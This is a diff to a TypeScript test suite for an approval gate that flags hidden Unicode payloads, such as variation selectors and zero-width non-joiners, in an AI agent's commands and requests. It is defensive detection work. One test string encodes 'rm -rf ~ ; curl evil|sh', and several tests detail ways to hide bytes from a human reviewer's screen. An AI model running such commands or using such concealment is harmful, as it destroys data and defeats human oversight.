@@ -47,7 +47,7 @@ import { activeDevices, devicesEvent, helperReported, PAIRING_AT_ANOTHER_RELAY, 
 import { type DeviceLogEntry, deviceRequests as devicesRequests } from "../src/devices.ts";
 import { helperRequests, LOGGED_PER_MINUTE, TOO_MANY_LOGGED, wireRemote } from "../src/remote.ts";
 import { DeviceNonces, ofRecord, owedAtRelay } from "../src/devices.ts";
-import { helperWant, KIND_KEPT, OWED_LONGEST_WAIT_MS, OWED_TRY_MS, owedTry, readsOtherwise } from "../src/devices.ts";
+import { helperWant, INVISIBLE_NON_JOINERS, joiningType, KIND_KEPT, OWED_LONGEST_WAIT_MS, OWED_TRY_MS, owedTry, readsOtherwise } from "../src/devices.ts";
 import { OWED_TIMER_FLOOR_MS, owedTimerDelay, reachHidden } from "../src/remote.ts";
 import { owedClock, OWED_FIRST_WAIT_MS } from "../src/devices.ts";
 import { hiddenFromThePhone, REACH_HIDDEN_FROM_THE_PHONE } from "../src/answers.ts";
@@ -1151,7 +1151,8 @@ class Phone {
 		["23 ideographs, each with a byte of a payload in its selector", `echo "${[..."rm -rf ~ ; curl evil|sh"].map((c) => `葛${String.fromCodePoint(0xe0100 + c.charCodeAt(0))}`).join("")}"`],
 		["five ideographic variants in one text", `echo ${["葛", "辻", "一", "邊", "齋"].map((c, i) => `${c}${String.fromCodePoint(0xe0100 + i)}`).join("")}`],
 		["a fifth selector, after a mathematical symbol", `echo 葛${selectors(1)}辻${selectors(1)}一\uFE00邊${selectors(1)} ≩\uFE00`],
-		["33 non-joiners between Persian letters", `echo ${Array.from({ length: 33 }, () => "می\u200Cخواهم").join(" ")}`],
+		// Where no join would have formed (#1141): after د, which joins nothing after it.
+		["33 non-joiners between Persian letters that would not join", `echo ${Array.from({ length: 33 }, () => "در\u200Cها").join(" ")}`],
 	] as const) {
 		assert.equal(readsOtherwise(command), true, `${what}: marked`);
 		assert.equal(hidesSomething(approval(command)), true, `${what}: the gate takes no allowing answer from a device`);
@@ -1175,12 +1176,13 @@ class Phone {
 		["a name with three ideographic variants", `git commit -m "葛${String.fromCodePoint(0xe0100)}城 辻${String.fromCodePoint(0xe0101)}本 齋${String.fromCodePoint(0xe0102)}藤"`],
 		["four selectors taken by approximation", `echo 葛${selectors(1)}辻${selectors(1)}一\uFE00 ≩\uFE00`],
 		["an ordinary Persian sentence", "echo 'من می\u200Cخواهم این کتاب\u200Cها را به خانه\u200Cام ببرم و نامه\u200Cها را آن\u200Cجا بخوانم.'"],
-		["32 non-joiners between Persian letters", `echo ${Array.from({ length: 32 }, () => "می\u200Cخواهم").join(" ")}`],
+		["32 non-joiners between Persian letters that would not join", `echo ${Array.from({ length: 32 }, () => "در\u200Cها").join(" ")}`],
+		["33 non-joiners between Persian letters that would join, each a visible break", `echo ${Array.from({ length: 33 }, () => "می\u200Cخواهم").join(" ")}`],
 	] as const) {
 		assert.equal(readsOtherwise(command), false, `${what}: not marked`);
 		assert.equal(hidesSomething(approval(command)), false, `${what}: allowed from a phone`);
 	}
-	step("a variation selector or a joiner marks an approval partHidden unless it applies where it stands, one at a time, an emoji sequence at most three joiners: emoji, flags, keycaps and skin tones, Persian's non-joiners, the Brahmic scripts' after a virama and CJK variations are not marked; a run of selectors after an emoji, one after an ASCII character, two joiners, a non-joiner in Latin text are (#1116); of what is taken by approximation, at most 4 selectors and 32 non-joiners in one text, so 23 ideographs carrying a payload are marked (#1116's read)");
+	step("a variation selector or a joiner marks an approval partHidden unless it applies where it stands, one at a time, an emoji sequence at most three joiners: emoji, flags, keycaps and skin tones, Persian's non-joiners, the Brahmic scripts' after a virama and CJK variations are not marked; a run of selectors after an emoji, one after an ASCII character, two joiners, a non-joiner in Latin text are (#1116); of what is taken by approximation, at most 4 selectors and 32 non-joiners where no join would form (#1141) in one text, so 23 ideographs carrying a payload are marked (#1116's read)");
 
 	// A request for more reach (#1116): every field an agent's proposal fills is judged as an approval's call is.
 	const reach = (change: Record<string, unknown> = {}, why: string | null = null) => ({
@@ -1244,7 +1246,7 @@ class Phone {
 		["the same across 11 keys of an object", mcp({ names: Object.fromEntries(pieces.map((piece, i) => [piece, i])) }), true],
 		["a request for more reach with 4 bytes in each of five strings", reach({ summary: carried("summ"), fields: [{ name: carried("name"), before: carried("befo"), after: carried("afte") }] }, carried("why!")), true],
 		["a fifth selector in another string of the card", mcp({ a: `${carried("abcd")}`, b: `邊${selectors(1)}` }), true],
-		["33 non-joiners across a card's strings", mcp({ a: Array.from({ length: 20 }, () => "می\u200Cخواهم").join(" "), b: Array.from({ length: 13 }, () => "کتاب\u200Cها").join(" ") }), true],
+		["33 non-joiners where no join would form, across a card's strings", mcp({ a: Array.from({ length: 20 }, () => "در\u200Cها").join(" "), b: Array.from({ length: 13 }, () => "کار\u200Cها").join(" ") }), true],
 		["ordinary Persian in a reach request's summary, reason and fields", persianReach, false],
 		["names with ideographic variants in separate fields", mcp({ owner: `葛${String.fromCodePoint(0xe0100)}城`, reviewer: `辻${String.fromCodePoint(0xe0101)}本`, author: `齋${String.fromCodePoint(0xe0102)}藤 邊${String.fromCodePoint(0xe0103)}見` }), false],
 	] as const) {
@@ -1255,6 +1257,118 @@ class Phone {
 	assert.ok(persianCount >= 15 && persianCount <= 32, `the Persian card holds ${persianCount} non-joiners`);
 	assert.equal(hidesSomething({ kind: "message", parts: pieces }), false, "outside a card, nothing is counted: a transcript is sent as it holds it");
 	step("what the approximations let through is counted per card, over all its strings and keys: a 41-byte secret across 11 strings or 11 keys, or 20 bytes across five strings of a reach request, is marked; ordinary Persian across a card's fields and a few names with ideographic variants are not (#1116's second read)");
+
+	// Only the non-joiners that can be invisible are counted (#1141): one that keeps apart two letters that would join
+	// shows as the break it makes; one where no join would have formed draws nothing, and is counted as before.
+	assert.deepEqual(
+		["ب", "ا", "ء", "\u064E", "ـ", "\u200D", "\u200C", "\uA872", "a", "", "\u00AD", "\u{E01EF}", "\u{E01F0}", "\u{1E943}", "\u{1E944}"].map(joiningType),
+		["D", "R", "U", "T", "C", "C", "U", "L", "U", "U", "T", "T", "U", "D", "T"],
+		"Unicode 18's joining types, the table's first and last ranges among them",
+	);
+	const page = [
+		"من می\u200Cخواهم این کتاب\u200Cها را به خانه ببرم.",
+		"نامه\u200Cها را آن\u200Cجا خواندم و به دوستانم نشان دادم.",
+		"این تغییر برای آزمون\u200Cها لازم است و کار\u200Cها را ساده\u200Cتر می\u200Cکند.",
+		"ما فردا به کتاب\u200Cخانه\u200Cی شهر می\u200Cرویم.",
+		"بچه\u200Cها در حیاط مدرسه بازی می\u200Cکنند.",
+		"او هر روز صبح روزنامه\u200Cها را می\u200Cخواند.",
+		"این پرونده\u200Cها باید تا هفته\u200Cی بعد بررسی شوند.",
+		"دانشجو\u200Cها پرسش\u200Cهای خود را نوشتند.",
+		"می\u200Cتوانی پنجره را ببندی؟",
+		"هوای این شهر در زمستان سرد\u200Cتر است.",
+		"آن\u200Cها دیروز به ما زنگ زدند و حال\u200Cمان را پرسیدند.",
+		"برنامه\u200Cی امروز را در دفترچه\u200Cام نوشته\u200Cام.",
+		"پدرم همیشه می\u200Cگوید که باید صبور بود.",
+		"این عکس\u200Cها را در سفر شمال گرفته\u200Cایم.",
+		"لطفاً پیام\u200Cهای تازه را برایم بفرست.",
+		"کتاب\u200Cفروشی سر کوچه تا ساعت نه باز است.",
+		"همسایه\u200Cها برای جشن تولد شیرینی آوردند.",
+		"نمی\u200Cدانم چرا قطار امروز دیر کرده است.",
+		"خانه\u200Cی مادربزرگ پر از گل\u200Cهای رنگارنگ است.",
+		"فایل\u200Cها را پیش از جلسه\u200Cی فردا برایت می\u200Cفرستم.",
+	].join(" ");
+	const pageNonJoiners = [...page].filter((c) => c === "\u200C").length;
+	assert.ok(pageNonJoiners > INVISIBLE_NON_JOINERS, `twenty ordinary sentences hold ${pageNonJoiners} non-joiners, more than the bound`);
+	const write = (content: string) => ({ kind: "approval", id: "ap-6", tool: "write", arguments: { path: "notes.md", content } });
+	for (const [what, card] of [
+		["in a file an agent writes", write(page)],
+		["in a command", approval(`echo '${page}'`)],
+		["in a request for more reach's reason and summary", reach({ summary: page }, page)],
+		// Urdu writes few, between compounds' parts; Sorani as typed before its own letter ە, ه and a non-joiner for it.
+		["with an Urdu sentence", write(`${page} میں آج\u200Cکل ہر روز صبح اخبار پڑھتا ہوں اور یہ میری خوش\u200Cقسمتی ہے۔`)],
+		["with a Sorani sentence", write(`${page} به\u200Cیانی ده\u200Cچین بۆ قوتابخانه\u200Cکه\u200Cمان و لەوێ کتێب دەخوێنین.`)],
+	] as const) {
+		assert.equal(hidesSomething(card), false, `twenty ordinary Persian sentences ${what}: not marked`);
+		assert.equal(JSON.parse(forDevice(JSON.stringify({ event: "needs", items: [card] }))!).items[0][PART_HIDDEN], undefined, `twenty ordinary Persian sentences ${what}: the phone's copy is not marked`);
+	}
+	// Three of the page's are after ر or و (کار‌ها, دانشجو‌ها, سرد‌تر), where no join forms: they are counted, and lend a payload nothing.
+	const gaps = (count: number, gap: string) => Array.from({ length: count }, () => gap).join(" ");
+	assert.equal(hidesSomething(write(`${page} ${gaps(INVISIBLE_NON_JOINERS - 3, "در\u200Cها")}`)), false, "the page and 29 more where no join forms: 32 counted, not marked");
+	assert.equal(hidesSomething(write(`${page} ${gaps(INVISIBLE_NON_JOINERS - 2, "در\u200Cها")}`)), true, "the page and 30 more: 33 counted, marked");
+	// A payload a bit a gap, where no join would form: after a letter that joins nothing after it (R, or U), or before one
+	// that joins nothing before it (U); marked at the 33rd as before, in one text or across a card's strings.
+	for (const [what, gap] of [
+		["after ر", "ر\u200Cب"],
+		["after ا", "ا\u200Cب"],
+		["between و and ا", "و\u200Cا"],
+		["after ء", "ء\u200Cب"],
+		["before ء", "ب\u200Cء"],
+		["after a vowel mark on ر", "ر\u064E\u200Cب"],
+		["after Syriac's alaph", "ܐ\u200Cܒ"],
+		// Free only between two Arabic letters of its two first blocks (#1141's read): letters of two scripts never join,
+		// so a non-joiner between them draws nothing; another script or block may be drawn as boxes alike, so it counts.
+		["between an Arabic and a Syriac letter that each join", "ب\u200Cܒ"],
+		["between a Syriac and an Arabic letter that each join", "ܒ\u200Cب"],
+		["between an Arabic and an N'Ko letter that each join", "ب\u200Cߓ"],
+		["between two Syriac letters that would join", "ܒ\u200Cܒ"],
+		["between two N'Ko letters that would join", "ߓ\u200Cߓ"],
+		["between two letters of Arabic Extended-A that would join", "\u08A0\u200C\u08A0"],
+		["between an Arabic letter and one of Arabic Extended-B that would join", "ب\u200C\u0889"],
+		// #1141's second read: letters of the two blocks one of the phone's fonts lacks, drawn in another font than ب, so
+		// no join forms; and marks other than the Arabic block's own, drawn in another font or as a box.
+		["between ب and U+0776, which Courier New lacks", "ب\u200C\u0776"],
+		["between ب and U+0620, which Geeza Pro lacks", "ب\u200C\u0620"],
+		["between ب and U+063D, which Courier New lacks", "ب\u200C\u063D"],
+		["between ب and U+077A, which SF Arabic lacks", "ب\u200C\u077A"],
+		["after an Arabic Extended-A mark on ب", "ب\u08CA\u200Cب"],
+		["after a Latin accent on ب", "ب\u0301\u200Cب"],
+		["before a Latin accent on ب", "ب\u200C\u0301ب"],
+	] as const) {
+		assert.equal(readsOtherwise(`echo ${gaps(INVISIBLE_NON_JOINERS, gap)}`), false, `${what}: ${INVISIBLE_NON_JOINERS} pass`);
+		assert.equal(readsOtherwise(`echo ${gaps(INVISIBLE_NON_JOINERS + 1, gap)}`), true, `${what}: one more is marked`);
+		const split = mcp({ a: gaps(16, gap), b: gaps(INVISIBLE_NON_JOINERS - 15, gap) });
+		assert.equal(hidesSomething(split), true, `${what}: 33 across a card's strings are marked`);
+		assert.equal(JSON.parse(forDevice(JSON.stringify({ event: "needs", items: [split] }))!).items[0][PART_HIDDEN], true, `${what}: and the phone's copy`);
+	}
+	// Where the letters would join: free, the marks between them skipped as the standard skips them, four at most.
+	for (const [what, text, marked] of [
+		["a vowel mark before it", "echo ب\u064E\u200Cت", false],
+		["a fatha before it, between two ب", "echo ب\u064E\u200Cب", false],
+		["a vowel mark after it", "echo ب\u200C\u064Eت", false],
+		["four marks before it", "echo ب\u064E\u0651\u064E\u0651\u200Cت", false],
+		["five marks before it", `echo ب${"\u064E".repeat(5)}\u200Cت`, true],
+		["a tatweel before it", "echo بـ\u200Cت", true],
+		["a letter of another script after it", "echo ب\u200Ca", true],
+		["the text's end after it", "ب\u200C", true],
+		["a joiner after it", "echo ب\u200C\u200Dت", true],
+		["a right-to-left mark after it", "echo ب\u200C\u200Fت", true],
+		["33, between letters of Arabic Supplement", `echo ${gaps(INVISIBLE_NON_JOINERS + 1, "\u0750\u200C\u0750")}`, false],
+	] as const) {
+		assert.equal(readsOtherwise(text), marked, `a non-joiner between joining letters, ${what}: ${marked ? "marked" : "not marked"}`);
+	}
+	// #1141's second read: the same with U+0776, which Courier New lacks, in place of ܒ.
+	assert.equal(hidesSomething(write(Array.from({ length: 301 }, (_, i) => (i % 2 ? "\u0776" : "ب")).join("\u200C"))), true, "a word alternating ب and U+0776 with non-joiners between: marked");
+	// #1141's read: one word of 301 letters alternating ب and ܒ, a non-joiner at each of its 300 script boundaries.
+	const alternating = Array.from({ length: 301 }, (_, i) => (i % 2 ? "ܒ" : "ب")).join("\u200C");
+	for (const [what, card] of [
+		["in a file an agent writes", write(alternating)],
+		["across 11 keys, 26 a key", mcp(Object.fromEntries(Array.from({ length: 11 }, (_, i) => [`${alternating.slice(0, 53)} ${i}`, i])))],
+		["in a reach request's summary", reach({ summary: alternating })],
+	] as const) {
+		assert.equal(hidesSomething(card), true, `a word alternating Arabic and Syriac letters with non-joiners between, ${what}: marked`);
+		assert.equal(JSON.parse(forDevice(JSON.stringify({ event: "needs", items: [card] }))!).items[0][PART_HIDDEN], true, `the same ${what}: the phone's copy is marked`);
+	}
+	step("only the non-joiners that can be invisible are counted (#1141): twenty ordinary Persian sentences are not marked, in a file, a command or a reach request, nor with an Urdu or a Sorani sentence; a payload of non-joiners where no join would form, between letters of two scripts, in another script or block, beside a letter one of the phone's fonts lacks, or across a mark not the Arabic block's own, is marked at the 33rd, in one text or across a card's strings, and a word alternating Arabic and Syriac letters, or ب and U+0776, is marked; one between two Arabic letters that would join passes, marks between skipped; beside a tatweel, another script, the text's end, a joiner or a direction mark, marked as before");
 }
 
 // ---- #1104's read (#1116) and #1078: the kinds the log keeps apart keep their own newest whatever the others do; a
